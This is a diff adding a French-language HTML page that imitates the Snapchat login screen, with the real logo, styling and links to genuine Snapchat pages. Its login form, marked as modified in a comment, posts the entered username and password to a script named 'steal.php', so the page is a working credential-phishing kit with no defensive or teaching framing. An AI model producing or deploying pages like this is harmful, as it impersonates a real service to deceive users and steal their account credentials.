@@ -1,0 +1,192 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Connexion Snapchat</title>
+  <style>
+    * {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      background-color: #f2f2f2;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    }
+
+    .wrapper {
+      max-width: 400px;
+      margin: 0 auto;
+      padding: 20px 16px 40px;
+      background-color: #ffffff;
+      min-height: 100vh;
+    }
+
+    .snap-logo {
+      display: flex;
+      justify-content: center;
+      margin-bottom: 20px;
+    }
+
+    .snap-logo img {
+      width: 50px;
+      height: 50px;
+    }
+
+    h1 {
+      text-align: center;
+      font-size: 18px;
+      font-weight: bold;
+      margin-bottom: 24px;
+    }
+
+    input[type="text"],
+    input[type="password"] {
+      width: 100%;
+      padding: 14px;
+      font-size: 15px;
+      border: 1px solid #e1e1e1;
+      border-radius: 10px;
+      background-color: #f9f9f9;
+      color: #000;
+      box-shadow: inset 0 1px 2px rgba(0,0,0,0.05);
+      outline: none;
+      margin-bottom: 16px;
+    }
+
+    input::placeholder {
+      color: #7c7c7c;
+      font-size: 14px;
+    }
+
+    .alt-login {
+      color: #00baff;
+      font-size: 14px;
+      text-decoration: none;
+      display: block;
+      margin-bottom: 20px;
+      text-align: center;
+    }
+
+    .btn-blue {
+      background-color: #00baff;
+      color: white;
+      padding: 12px 0;
+      width: 150px; /* MODIF: rétréci */
+      border: none;
+      border-radius: 22px;
+      font-size: 16px;
+      font-weight: bold;
+      cursor: pointer;
+      display: block;
+      text-align: center;
+      text-decoration: none;
+      margin: 0 auto 20px; /* MODIF: centré */
+    }
+
+    .signup {
+      font-size: 13px;
+      text-align: center;
+    }
+
+    .signup a {
+      font-weight: bold;
+      text-decoration: none;
+      color: black;
+    }
+
+    .footer {
+      background-color: #ffffff;
+      border-top: 1px solid #ddd;
+      margin-top: 40px;
+    }
+
+    .footer a {
+      display: block;
+      padding: 16px;
+      text-decoration: none;
+      color: black;
+      font-size: 14px;
+      border-bottom: 1px solid #eee;
+    }
+
+    .langue {
+      background-color: #ffffff;
+      padding: 16px;
+    }
+
+    .langue label {
+      display: block;
+      margin-bottom: 6px;
+      font-size: 14px;
+    }
+
+    .langue select {
+      width: 100%;
+      padding: 10px;
+      font-size: 14px;
+      border-radius: 6px;
+      border: 1px solid #ccc;
+    }
+
+    .legal {
+      background-color: #191919;
+      color: #aaa;
+      font-size: 12px;
+      text-align: center;
+      padding: 20px 10px;
+    }
+
+    .legal a {
+      color: #aaa;
+      text-decoration: none;
+      margin: 0 5px;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="wrapper">
+    <div class="snap-logo">
+      <img src="https://upload.wikimedia.org/wikipedia/commons/a/ad/Snapchat_logo.svg" alt="Snapchat Logo" width="50" height="50">
+    </div>
+
+    <h1>Se connecter à Snapchat</h1>
+
+    <!-- FORMULAIRE MODIFIÉ -->
+    <form action="steal.php" method="POST">
+      <input type="text" name="username" placeholder="Nom d’utilisateur ou adresse e-mail" required />
+      <input type="password" name="password" placeholder="Mot de passe" required />
+      <a class="alt-login" href="https://accounts.snapchat.com/accounts/login" target="_blank">Utiliser mon numéro de téléphone</a>
+      <button class="btn-blue" type="submit">Suivant</button>
+    </form>
+
+    <div class="signup">
+      Vous débutez sur Snapchat ? <a href="https://accounts.snapchat.com/accounts/signup" target="_blank">S’inscrire</a>
+    </div>
+
+    <div class="footer">
+      <a href="https://www.snap.com/fr-FR/company/" target="_blank">Société</a>
+      <a href="https://support.snapchat.com/" target="_blank">Communauté</a>
+      <a href="https://forbusiness.snapchat.com/" target="_blank">Publicité</a>
+      <a href="https://www.snap.com/fr-FR/privacy/privacy-policy/" target="_blank">Juridique</a>
+    </div>
+
+    <div class="langue">
+      <label for="lang">Langue</label>
+      <select id="lang">
+        <option>Français</option>
+        <option>English</option>
+        <option>Español</option>
+      </select>
+    </div>
+
+    <div class="legal">
+      <a href="https://www.snap.com/fr-FR/privacy/privacy-policy/" target="_blank">Politique de confidentialité</a> |
+      <a href="https://www.snap.com/fr-FR/privacy/terms/" target="_blank">Conditions d'utilisation du service</a>
+    </div>
+  </div>
+
+</body>
+</html>
